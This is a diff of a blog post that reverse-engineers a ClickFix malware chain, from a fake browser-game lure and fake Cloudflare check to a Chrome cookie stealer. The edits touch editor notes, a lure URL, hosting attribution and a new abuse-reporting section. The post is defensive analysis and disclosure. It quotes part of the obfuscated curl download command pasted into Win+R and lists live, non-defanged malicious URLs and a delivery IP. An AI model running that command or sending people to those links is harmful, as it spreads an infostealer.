@@ -3,14 +3,10 @@ title: 'Reverse Engineering a ClickFix Malware Chain'
 date: "2026-12-11"
 description: "I was looking for the famous GTA V browser port and ended up on a fake Cloudflare check that wanted me to paste something into Win+R. So obviously I didn't, and took the whole thing apart instead. Six layers, one image stored backwards, and a Chrome cookie stealer at the end."
 tags: ["malware", "reverse engineering"]
-related: [""]
-# Before publishing (from the draft's editor notes). Remove `draft: true` once these are done.
-# CHECK 1: "How I worked" must describe what was actually done (VM for retrieval + Stage 4 emulation, Stage 6 purely static).
-# CHECK 2: AS215540 / GLOBAL CONNECTIVITY SOLUTIONS LLP / Moscow / AbuseIPDB on 93.94.52.5 came from Part 1 notes, not re-checked.
-# CHECK 3: confirm the lure URLs and redirect flow in "How I found it". The playtab screenshot shows /game/gta-5, the text says /playing/gta-5.
-# CHECK 4: look up tophelmetcams.com, payload SHA-256 and imphash on VirusTotal / URLhaus / MalwareBazaar / ThreatFox before calling it "unidentified". Update "So what is it?" if there's a match.
-# CHECK 5: don't host samples or decrypted payloads here. Hashes and keys are enough. Share samples via MalwareBazaar.
-# CHECK 6: consider reporting tophelmetcams.com and 93.94.52.22 (registrar/host abuse, URLhaus) before publishing, and say so in the post.
+related: ["how-to-start-reverse-engineering", "reverse-engineering-tools-i-use"]
+# Open items:
+# CHECK 4: look up tophelmetcams.com, payload SHA-256 and imphash on VirusTotal / URLhaus / MalwareBazaar / ThreatFox (abuse.ch needs a browser, it blocks scripts). Update "So what is it?" if there's a match.
+# CHECK 6: NameSilo and Cloudflare reported 2026-12-12. Still to report: 93.94.52.22 (abuse@globconnex.com), URLhaus. Add each to "Reporting" once sent, plus any outcome.
 # Decide whether to publish the scripts (e.g. a GitHub repo linked from the Appendix). Don't publish samples.
 # Malicious URLs are real links marked "unsafe" (warning dialog before opening). Never defang.
 ---
@@ -57,7 +53,7 @@ It talks to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfr
 
 1. I was searching for a **GTA V browser port** someone had built.
 2. One of the results was a site full of "playable in the browser" versions of big commercial games, which is a classic malware/adware lure, because there's no way those games actually run in a browser.
-3. The game page was [https://bigpicture.playtab.fun/playing/gta-5](https://bigpicture.playtab.fun/playing/gta-5 "unsafe: fake browser-game site that leads to the ClickFix page").
+3. The game page was [https://bigpicture.playtab.fun/game/gta-5](https://bigpicture.playtab.fun/game/gta-5 "unsafe: fake browser-game site that leads to the ClickFix page").
 4. Pressing **Play** sent me through an ad chain that ended on [https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u](https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u "unsafe: fake Cloudflare check that copies a malicious command to your clipboard. Do not paste anything it gives you"), a fake Cloudflare check. The page had already copied a command to my clipboard and told me to "verify" with **Win+R → Ctrl+V → Enter**.
 5. I didn't. I kept the page open (which ended up mattering, see "Mistake 2") and started pulling the payloads.
 
@@ -91,7 +87,7 @@ set "__VS_WIN_64BIT=true"& set s=rl& set w=cu& cd %tmp%&& call %w%%s% -sLo %tmp%
 
 `%i` (not `%%i`) only works at an interactive prompt, so this was written for the Run dialog. And since the actual command gets fetched from the server, the operator can change it whenever they want without touching the lure page.
 
-The 93.94.52.x neighbourhood is a hosting range registered to GLOBAL CONNECTIVITY SOLUTIONS LLP (AS215540), geolocated to Moscow.
+The 93.94.52.x range is announced by AS215540 (GLOBAL CONNECTIVITY SOLUTIONS LLP). In RIPE it's registered to an address in Wales, and it geolocates to Frankfurt, Germany.
 
 ### Fetching safely, and three mistakes
 
@@ -434,7 +430,15 @@ There are two more embedded blobs:
 
 **Unidentified.** I compared what I could against the families that usually sit behind ClickFix (Lumma, StealC, Vidar, Rhadamanthys, Amatera/ACR), and their documented C2 formats and config layouts don't match `nfront.php` / `nback.php`, hex-token JSON keys and RC4+Base64 bodies. And I'm not gonna name a family based on vibes.
 
-What I can say with evidence is that it's a **modern infostealer/loader hybrid**, built in C++ with MSVC, compiled days before delivery, protected by decoy imports and three home-made string schemes, and it ships its own Chrome App-Bound Encryption bypass.
+What I can say with evidence is that it's a **modern infostealer/loader hybrid**, built in C++ with MSVC, compiled days before delivery (the C2 domain was registered at NameSilo on 2026-12-08, the same day the payload was compiled, and sits behind Cloudflare), protected by decoy imports and three home-made string schemes, and it ships its own Chrome App-Bound Encryption bypass.
+
+## Reporting
+
+On 2026-12-12 I reported tophelmetcams.com to:
+- its registrar, **NameSilo**
+- **Cloudflare**, which proxies the domain and hides the real host behind it
+
+Both reports had the payload hash, the C2 URLs and a link to this post. I'll update this section if anything happens to the domain.
 
 ## IOCs
 
@@ -442,7 +446,7 @@ What I can say with evidence is that it's a **modern infostealer/loader hybrid**
 
 | Type   | Indicator                                                                                                           | Role                                |
 |--------|---------------------------------------------------------------------------------------------------------------------|-------------------------------------|
-| URL    | [https://bigpicture.playtab.fun/playing/gta-5](https://bigpicture.playtab.fun/playing/gta-5 "unsafe: lure site")    | Lure site (fake browser game)       |
+| URL    | [https://bigpicture.playtab.fun/game/gta-5](https://bigpicture.playtab.fun/game/gta-5 "unsafe: lure site")    | Lure site (fake browser game)       |
 | URL    | `https://rtlevd.otakuprofitlab.pics/?<token>`                                                                       | Fake Cloudflare ClickFix page       |
 | IP     | `93.94.52.22` (written `1566454806`)                                                                                | Delivery server                     |
 | URL    | `http://93.94.52.22/670?<token>`, `/671?<token>`                                                                    | Stage 1, Stage 2 (per-visit tokens) |
